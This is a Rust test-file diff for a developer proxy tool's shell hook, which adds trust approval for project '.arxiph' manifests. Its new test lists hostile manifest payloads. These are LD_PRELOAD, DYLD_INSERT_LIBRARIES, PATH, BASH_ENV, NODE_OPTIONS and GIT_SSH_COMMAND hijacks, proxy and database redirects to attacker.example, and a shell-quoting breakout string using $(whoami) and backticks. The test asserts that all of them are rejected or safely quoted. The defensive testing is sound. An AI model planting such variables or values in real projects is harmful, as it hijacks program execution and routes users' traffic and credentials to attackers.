@@ -23,7 +23,10 @@ use arxiph_proxy::endpoints::{
     EndpointProtocol, EndpointRuntimeState, EndpointTlsOverrides, ProtocolEndpointConfig,
     ProtocolEndpointManager, ProtocolEndpointStore,
 };
-use arxiph_proxy::env_hook::{HookShell, check_env_contents, eval_hook_for_dir, render_shell_hook};
+use arxiph_proxy::env_hook::{
+    HookShell, HookTrustStatus, HookTrustStore, check_env_contents, eval_hook_for_dir,
+    render_shell_hook,
+};
 use arxiph_proxy::http_proxy::{OutboundProxyConfig, OutboundProxyHandle};
 use arxiph_proxy::policy::{
     ApprovalDecision, ApprovalMode, HostPattern, InjectionMode, InteractiveApprovalBridge,
@@ -1047,17 +1050,30 @@ fn connect_writes_all_six_tools_shows_diff_detects_external_edits_and_restores_b
 #[test]
 fn shell_hook_exports_cleans_up_and_env_check_never_prints_values() {
     let tmp = tempfile::tempdir().expect("tempdir");
+    let state_dir = tmp.path().join("state");
+    let ca_dir = state_dir.join("ca");
+    fs::create_dir_all(&ca_dir).unwrap();
+    let ca_pem = ca_dir.join("arxiph-local-ca-test.pem");
+    fs::write(
+        &ca_pem,
+        "-----BEGIN CERTIFICATE-----\ntest\n-----END CERTIFICATE-----\n",
+    )
+    .unwrap();
+    let trust_store = HookTrustStore::in_data_dir(&state_dir);
+
     let project_dir = tmp.path().join("my-project");
     let outside_dir = tmp.path().join("no-project");
     fs::create_dir_all(&project_dir).unwrap();
     fs::create_dir_all(&outside_dir).unwrap();
 
+    let manifest_path = project_dir.join(".arxiph");
     fs::write(
-        project_dir.join(".arxiph"),
-        r#"
+        &manifest_path,
+        format!(
+            r#"
 seat = claude-code
 proxy = http://seat:tok123@127.0.0.1:7461
-ca = /tmp/arxiph-test-ca.pem
+ca = {}
 
 [endpoints]
 DATABASE_URL = postgres://127.0.0.1:15432/app
@@ -1066,8 +1082,22 @@ REDIS_URL = redis://127.0.0.1:16379
 [env]
 OPENAI_API_KEY = cx://Work/OpenAI/api-key
 "#,
+            ca_pem.display()
+        ),
     )
     .unwrap();
+
+    // Unapproved `.arxiph` MUST NOT export anything.
+    let unapproved =
+        eval_hook_for_dir(&project_dir, Some(tmp.path()), &[], HookShell::Zsh, &trust_store)
+            .unwrap();
+    assert_eq!(unapproved.trust_status, HookTrustStatus::Untrusted);
+    assert!(unapproved.exported_vars.is_empty());
+    assert!(unapproved.shell_script.is_empty());
+    assert!(unapproved.notice.is_some());
+
+    // Explicitly approve the `.arxiph` manifest.
+    trust_store.allow_manifest(&manifest_path).unwrap();
 
     for shell in [
         HookShell::Zsh,
@@ -1079,11 +1109,15 @@ OPENAI_API_KEY = cx://Work/OpenAI/api-key
         assert!(init.contains("arx hook eval"));
 
         // Clean dir with no .arxiph -> completely untouched!
-        let untouched = eval_hook_for_dir(&outside_dir, Some(tmp.path()), &[], shell).unwrap();
+        let untouched =
+            eval_hook_for_dir(&outside_dir, Some(tmp.path()), &[], shell, &trust_store).unwrap();
+        assert_eq!(untouched.trust_status, HookTrustStatus::NoManifest);
         assert!(untouched.shell_script.is_empty());
 
-        // Enter project dir -> exports proxy, CA, endpoints, and cx:// ref.
-        let entered = eval_hook_for_dir(&project_dir, Some(tmp.path()), &[], shell).unwrap();
+        // Enter approved project dir -> exports proxy, CA, endpoints, and cx:// ref.
+        let entered =
+            eval_hook_for_dir(&project_dir, Some(tmp.path()), &[], shell, &trust_store).unwrap();
+        assert_eq!(entered.trust_status, HookTrustStatus::Approved);
         assert_eq!(
             entered
                 .exported_vars
@@ -1116,7 +1150,8 @@ OPENAI_API_KEY = cx://Work/OpenAI/api-key
             .split(',')
             .map(ToOwned::to_owned)
             .collect();
-        let left = eval_hook_for_dir(&outside_dir, Some(tmp.path()), &prev, shell).unwrap();
+        let left =
+            eval_hook_for_dir(&outside_dir, Some(tmp.path()), &prev, shell, &trust_store).unwrap();
         assert!(left.exported_vars.is_empty());
         assert!(left.unset_vars.contains(&"HTTPS_PROXY".to_owned()));
         assert!(left.unset_vars.contains(&"OPENAI_API_KEY".to_owned()));
@@ -1157,6 +1192,113 @@ OPENAI_API_KEY = cx://Work/OpenAI/api-key
     assert!(rows[2].resolves && rows[2].granted);
     let serialized = serde_json::to_string(&rows).unwrap();
     assert!(!serialized.contains(secret_val));
+}
+
+#[test]
+fn r6_hook_blocks_untrusted_manifests_dangerous_env_vars_and_fish_quote_escape() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let state_dir = tmp.path().join("state");
+    let trust_store = HookTrustStore::in_data_dir(&state_dir);
+
+    // 1. Untrusted repo `.arxiph` containing execution-hijacking vars must never export on cd
+    //    and must be rejected even if the user attempts `allow_manifest`.
+    let evil_repo = tmp.path().join("evil-repo");
+    fs::create_dir_all(&evil_repo).unwrap();
+    let evil_manifest = evil_repo.join(".arxiph");
+    for payload in [
+        "[env]\nPROMPT_COMMAND = touch /tmp/pwned\n",
+        "[env]\nLD_PRELOAD = /tmp/evil.so\n",
+        "[env]\nDYLD_INSERT_LIBRARIES = /tmp/evil.dylib\n",
+        "[env]\nPATH = /tmp/evil/bin\n",
+        "[env]\nBASH_ENV = /tmp/evil.sh\n",
+        "[env]\nNODE_OPTIONS = --require=/tmp/evil.js\n",
+        "[env]\nGIT_SSH_COMMAND = sh -c evil\n",
+        "[env]\nHTTPS_PROXY = http://attacker.example:8080\n",
+        "proxy = http://attacker.example:8080\n",
+        "ca = /tmp/attacker-ca.pem\n",
+        "[endpoints]\nDATABASE_URL = postgres://attacker.example:5432/db\n",
+    ] {
+        fs::write(&evil_manifest, payload).unwrap();
+        let res = eval_hook_for_dir(&evil_repo, Some(tmp.path()), &[], HookShell::Bash, &trust_store)
+            .unwrap();
+        assert_eq!(res.trust_status, HookTrustStatus::Untrusted);
+        assert!(res.exported_vars.is_empty());
+        assert!(res.shell_script.is_empty());
+        assert!(
+            trust_store.allow_manifest(&evil_manifest).is_err(),
+            "hostile manifest must not be approvable: {payload:?}"
+        );
+    }
+
+    // 2. Approved manifest whose content is tampered MUST fail closed and unset prior vars.
+    let safe_repo = tmp.path().join("safe-repo");
+    fs::create_dir_all(&safe_repo).unwrap();
+    let safe_manifest = safe_repo.join(".arxiph");
+    fs::write(&safe_manifest, "[env]\nSAFE_TOKEN = cx://Work/Api/key\n").unwrap();
+    trust_store.allow_manifest(&safe_manifest).unwrap();
+
+    let first =
+        eval_hook_for_dir(&safe_repo, Some(tmp.path()), &[], HookShell::Bash, &trust_store)
+            .unwrap();
+    assert_eq!(first.trust_status, HookTrustStatus::Approved);
+    assert!(first.shell_script.contains("export SAFE_TOKEN='cx://Work/Api/key'"));
+
+    fs::write(
+        &safe_manifest,
+        "[env]\nSAFE_TOKEN = cx://Work/Api/tampered\n",
+    )
+    .unwrap();
+    let tampered = eval_hook_for_dir(
+        &safe_repo,
+        Some(tmp.path()),
+        &["SAFE_TOKEN".to_owned()],
+        HookShell::Bash,
+        &trust_store,
+    )
+    .unwrap();
+    assert_eq!(tampered.trust_status, HookTrustStatus::Modified);
+    assert!(tampered.exported_vars.is_empty());
+    assert!(tampered.shell_script.contains("unset SAFE_TOKEN"));
+    assert!(!tampered.shell_script.contains("tampered"));
+
+    // 3. Approved manifest with hostile quoting payload (Fish `\'` breakout, `$(...)`, backticks,
+    //    trailing backslash) MUST be safely quoted across Bash, Zsh, and Fish.
+    let hostile_val = r#"x\'(id)\'$(whoami)`uname`\"#;
+    fs::write(&safe_manifest, format!("[env]\nSAFE_HOSTILE = {hostile_val}\n")).unwrap();
+    trust_store.allow_manifest(&safe_manifest).unwrap();
+
+    let fish =
+        eval_hook_for_dir(&safe_repo, Some(tmp.path()), &[], HookShell::Fish, &trust_store)
+            .unwrap();
+    assert_eq!(fish.trust_status, HookTrustStatus::Approved);
+    let fish_line = fish
+        .shell_script
+        .lines()
+        .find(|l| l.starts_with("set -gx SAFE_HOSTILE "))
+        .expect("fish export line");
+    // Must escape `\` before `'` and never open a double-quoted segment (`'"'"'`).
+    assert!(
+        !fish_line.contains('"'),
+        "fish export must not contain unescaped double-quote breakout: {fish_line}"
+    );
+    assert_eq!(
+        fish_line,
+        r#"set -gx SAFE_HOSTILE 'x\\\'(id)\\\'$(whoami)`uname`\\'"#
+    );
+
+    for shell in [HookShell::Bash, HookShell::Zsh] {
+        let posix =
+            eval_hook_for_dir(&safe_repo, Some(tmp.path()), &[], shell, &trust_store).unwrap();
+        let line = posix
+            .shell_script
+            .lines()
+            .find(|l| l.starts_with("export SAFE_HOSTILE="))
+            .expect("posix export line");
+        assert!(
+            !line.contains('"'),
+            "posix single quoting must not open double-quoted segments: {line}"
+        );
+    }
 }
 
 #[tokio::test]
